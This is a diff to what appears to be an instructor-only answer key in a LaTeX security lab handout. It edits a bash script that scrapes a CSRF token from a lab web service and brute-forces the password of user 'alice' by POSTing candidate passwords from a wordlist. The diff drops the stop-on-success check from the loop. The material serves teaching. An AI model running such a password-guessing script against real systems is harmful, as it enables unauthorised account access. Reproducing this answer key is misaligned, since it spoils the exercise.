@@ -165,12 +165,10 @@ The complete working attack (answer key --- instructor only):
 tok=$(curl -s -c /tmp/j http://10.10.10.10:8077/support \
       | grep -oP '(?<=name="csrf" content=")[^"]+')
 while read -r pw; do
-  code=$(curl -s -o /dev/null -w '%{http_code}' -b /tmp/j \
-         -X POST http://10.10.10.10:8077/support/api/login \
-         -H "X-CSRF-Token: $tok" -H 'Content-Type: application/json' \
-         --data "{\"name\":\"alice\",\"password\":\"$pw\"}")
-  echo "$code  $pw"
-  [ "$code" = 200 ] && { echo "==> alice: $pw"; break; }
+  curl -s -o /dev/null -w "%{http_code}  $pw\n" -b /tmp/j \
+    -X POST http://10.10.10.10:8077/support/api/login \
+    -H "X-CSRF-Token: $tok" -H 'Content-Type: application/json' \
+    --data "{\"name\":\"alice\",\"password\":\"$pw\"}"
 done < ~/Desktop/attacks/candidate-passwords.txt
 \end{shbox}
 
